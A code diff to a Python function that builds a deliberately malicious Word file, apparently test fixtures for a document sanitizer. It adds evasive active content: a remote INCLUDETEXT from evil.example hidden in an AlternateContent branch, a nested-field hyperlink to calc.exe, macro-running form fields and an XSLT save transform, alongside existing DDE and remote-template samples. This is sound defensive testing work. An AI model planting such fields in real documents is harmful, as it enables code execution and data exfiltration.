@@ -579,10 +579,10 @@ def complex_field(instruction, result=None, dirty=False):
 
 def docx_active_content(entries):
     """Active and external content in the parts a docx output keeps (§10.4, C70), one concern per
-    part: objects, controls and imported content (header 1), fields (header 2), a text box's own
-    field story (header 3), Strict namespaces (header 4, which only a body section break refers
-    to), links (footer 1), and nothing to remove (footer 2); the settings' attached template, mail
-    merge and updating on open; and a web frame loaded from outside."""
+    part: objects, controls and imported content (header 1), fields and form field macros (header
+    2), a text box's own field story (header 3), Strict namespaces (header 4, which only a body
+    section break refers to), links (footer 1), and nothing to remove (footer 2); the settings'
+    attached template, mail merge, transform on saving and updating on open; and a frame set."""
     parts = dict(entries)
     hdr = lambda body, ns=WORD_NS: f"{DECL}<w:hdr {ns}>{body}</w:hdr>"
     ftr = lambda body: f"{DECL}<w:ftr {WORD_NS}>{body}</w:ftr>"
@@ -627,6 +627,22 @@ def docx_active_content(entries):
     split = (wr('<w:fldChar w:fldCharType="begin"/>') + wr('<w:instrText xml:space="preserve"> dde</w:instrText>')
              + wr('<w:instrText xml:space="preserve">&#97;uto c:\\\\x.exe</w:instrText>')
              + wr('<w:fldChar w:fldCharType="separate"/>') + wr("<w:t>Split</w:t>") + wr('<w:fldChar w:fldCharType="end"/>'))
+    # A type Word may read otherwise: an allowed word in an alternate's branch before a refused one.
+    hidden = (wr('<w:fldChar w:fldCharType="begin"/>')
+              + wr('<mc:AlternateContent><mc:Choice Requires="w14"><w:instrText xml:space="preserve"> </w:instrText></mc:Choice>'
+                   '<mc:Fallback><w:instrText xml:space="preserve">PAGE </w:instrText></mc:Fallback></mc:AlternateContent>')
+              + wr('<w:instrText xml:space="preserve">INCLUDETEXT "\\\\evil.example\\share\\a.docx"</w:instrText>')
+              + wr('<w:fldChar w:fldCharType="separate"/>') + wr("<w:t>Alternate</w:t>") + wr('<w:fldChar w:fldCharType="end"/>'))
+    # A hyperlink whose destination is a nested field's result.
+    nested_link = (wr('<w:fldChar w:fldCharType="begin"/>') + wr('<w:instrText xml:space="preserve">HYPERLINK "</w:instrText>')
+                   + complex_field('QUOTE "file:///C:/Windows/System32/calc.exe"', "file:///C:/Windows/System32/calc.exe")
+                   + wr('<w:instrText>"</w:instrText>')
+                   + wr('<w:fldChar w:fldCharType="separate"/>') + wr("<w:t>Nested link</w:t>") + wr('<w:fldChar w:fldCharType="end"/>'))
+    # A form field that runs macros on entry and exit; the field stays.
+    form = (wr('<w:fldChar w:fldCharType="begin"><w:ffData><w:name w:val="Text1"/><w:enabled/>'
+               '<w:entryMacro w:val="AutoEvil"/><w:exitMacro w:val="Project.Module.Run"/><w:textInput/></w:ffData></w:fldChar>')
+            + wr('<w:instrText xml:space="preserve"> FORMTEXT </w:instrText>')
+            + wr('<w:fldChar w:fldCharType="separate"/>') + wr("<w:t>Form</w:t>") + wr('<w:fldChar w:fldCharType="end"/>'))
     parts["word/header2.xml"] = hdr(
         wp(wr("<w:t>Page </w:t>"), complex_field(" PAGE ", "1"), wr("<w:t> of </w:t>"),
            '<w:fldSimple w:instr=" NUMPAGES "><w:r><w:t>3</w:t></w:r></w:fldSimple>')
@@ -637,7 +653,8 @@ def docx_active_content(entries):
         + wp(complex_field(' INCLUDEPICTURE "https://tracker.example/pixel.png" \\d '))
         + wp(complex_field(' HYPERLINK "file:///C:/Windows/System32/calc.exe" ', "Help"))
         + wp(split) + wp(computed) + wp(holding)
-        + wp('<w:fldSimple w:instr="PAGE" w:dirty="true"><w:r><w:t>1</w:t></w:r></w:fldSimple>'))
+        + wp('<w:fldSimple w:instr="PAGE" w:dirty="true"><w:r><w:t>1</w:t></w:r></w:fldSimple>')
+        + wp(hidden) + wp(nested_link) + wp(form))
 
     # Header 3: a text box inside an allowed field's result; its own story holds a refused field.
     box = (f'<w:pict><v:shape id="_x0000_s1027" style="width:144pt;height:36pt"><v:textbox><w:txbxContent>'
@@ -683,11 +700,15 @@ def docx_active_content(entries):
         '<w:mailMerge><w:mainDocumentType w:val="formLetters"/><w:linkToQuery/><w:dataType w:val="native"/>'
         '<w:connectString w:val="Provider=Microsoft.ACE.OLEDB.12.0;Data Source=\\\\evil.example\\share\\customers.accdb"/>'
         '<w:query w:val="SELECT * FROM `Customers`"/><w:dataSource r:id="rId2"/></w:mailMerge>'
-        '<w:defaultTabStop w:val="720"/><w:evenAndOddHeaders/><w:updateFields w:val="true"/>'
+        '<w:defaultTabStop w:val="720"/><w:evenAndOddHeaders/><w:useXSLTWhenSaving/><w:saveThroughXslt r:id="rId3"/>'
+        '<w:updateFields w:val="true"/>'
         '<w:footnotePr><w:footnote w:id="-1"/><w:footnote w:id="0"/></w:footnotePr><w:compat><w:compatSetting w:name="compatibilityMode" w:uri="http://schemas.microsoft.com/office/word" w:val="15"/></w:compat></w:settings>')
     add_rels(parts, "word/_rels/settings.xml.rels",
              ("rId1", "attachedTemplate", "https://evil.example/templates/brand.dotm", True),
-             ("rId2", "mailMergeSource", "file://evil.example/share/customers.accdb", True))
+             ("rId2", "mailMergeSource", "file://evil.example/share/customers.accdb", True),
+             ("rId3", "transform", "transform.xsl", False))
+    parts["word/transform.xsl"] = ('<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform">'
+                                   '<xsl:template match="/"/></xsl:stylesheet>')
     parts["word/webSettings.xml"] = (
         f'{DECL}<w:webSettings {WORD_NS}><w:frameset><w:frame><w:name w:val="Left"/><w:sourceFileName r:id="rId1"/></w:frame></w:frameset>'
         '<w:optimizeForBrowser/></w:webSettings>')
@@ -721,6 +742,7 @@ def docx_active_content(entries):
         '<Default Extension="bin" ContentType="application/vnd.ms-office.activeX"/>'
         '<Default Extension="htm" ContentType="application/xhtml+xml"/>'
         '<Default Extension="png" ContentType="image/png"/>'
+        '<Default Extension="xsl" ContentType="application/xslt+xml"/>'
         + "".join(f'<Override PartName="/word/embeddings/oleObject{n}.bin" ContentType="application/vnd.openxmlformats-officedocument.oleObject"/>' for n in range(1, 4))
         + '<Override PartName="/word/activeX/activeX1.xml" ContentType="application/vnd.ms-office.activeX+xml"/>'
         + "".join(f'<Override PartName="/{name}" ContentType="{WML}.{kind}+xml"/>' for name, kind in overrides) + "</Types>"))
